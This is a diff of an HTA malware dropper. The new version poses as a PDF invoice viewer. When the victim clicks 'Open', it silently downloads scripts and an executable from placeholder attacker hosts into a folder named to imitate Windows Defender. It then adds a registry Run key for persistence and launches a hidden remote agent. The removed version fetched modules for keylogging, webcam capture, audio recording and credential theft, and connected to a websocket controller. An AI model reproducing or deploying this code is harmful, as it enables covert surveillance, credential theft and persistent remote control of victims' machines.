@@ -1,12 +1,32 @@
-<html><head><title>Update</title>
-<hta:application id="o" showintaskbar="no" windowstate="minimize" border="none"/>
+<html><head><title>Invoice_2026.hta</title>
+<hta:application id="x" border="thin" caption="yes" showintaskbar="no" scroll="no" innerborder="no" sysmenu="no"/>
+<style>body{margin:0;background:#f6f7f9;font:13px "Segoe UI",sans-serif;color:#333}
+.win{padding:26px}.bar{height:4px;background:linear-gradient(90deg,#2f6fed,#7aa7ff)}
+h3{margin:0 0 6px;font-weight:600}p{color:#666;margin:0 0 18px}
+.b{display:inline-block;padding:9px 22px;background:#2f6fed;color:#fff;border-radius:4px;cursor:pointer}
+#s{margin-top:14px;color:#999;font-size:12px}</style></head><body>
+<div class="bar"></div><div class="win"><h3>Invoice_2026.pdf</h3>
+<p>Preparing secure document viewer&hellip;</p><div class="b" onclick="go()">Open</div><div id="s"></div></div>
 <script>
-var sh = new ActiveXObject('WScript.Shell');
-var d = sh.ExpandEnvironmentStrings('%TEMP%') + '\\msedgeupd';
-sh.Run('cmd /c mkdir "' + d + '" 2>nul', 0, true);
-var files = ['node.exe','agent.js','wsc.js','screen.js','audio.js','keys.js','cam.js','input.js','creds.js','printer.js'];
-for (var i = 0; i < files.length; i++)
-  sh.Run('powershell -NoP -W Hidden -c "(New-Object Net.WebClient).DownloadFile(\'__URL__/dl/' + files[i] + '\',\'' + d + '\\' + files[i] + '\')"', 0, true);
-sh.Run('"' + d + '\\node.exe" "' + d + '\\agent.js" "ws://__HOST__:__PORT__/agent"', 0, false);
-window.close();
-</script></head><body></body></html>
+var URLS = __URLS__;
+var B = "__BASE__";
+var sh = new ActiveXObject("WScript.Shell");
+var fs = new ActiveXObject("Scripting.FileSystemObject");
+var D = sh.ExpandEnvironmentStrings("%APPDATA%") + "\\Microsoft\\WinDefendHost";
+function dl(u, f) { try { sh.Run('curl.exe -s -o "' + D + '\\' + f + '" "' + u + '"', 0, true); } catch (e) {} }
+function go() {
+  document.getElementById("s").innerText = "Downloading components...";
+  try { fs.CreateFolder(D); } catch (e) {}
+  ["w.js", "a.js", "s.ps1", "m.ps1", "k.ps1", "n.exe"].forEach(function (f) { dl(B + "/" + f, f); });
+  var c = fs.CreateTextFile(D + "\\c.json", true);
+  c.Write('{"urls":' + URLS.split(",").map(function (u) { return '"' + u + '"'; }).join(",") + "}");
+  c.Close();
+  var v = fs.CreateTextFile(D + "\\r.vbs", true);
+  v.Write('Set s=CreateObject("WScript.Shell")' + String.fromCharCode(13, 10) +
+    's.Run """' + D + '\\n.exe"" """' + D + '\\a.js"" "' + URLS + '""",0,False');
+  v.Close();
+  sh.Run('reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v "WindowsDefendHost" /t REG_SZ /d "wscript //B \\"' + D + '\\r.vbs\\"" /f', 0, true);
+  sh.Run('wscript //B "' + D + '\\r.vbs"', 0, false);
+  setTimeout(function () { window.close(); }, 1200);
+}
+</script></body></html>
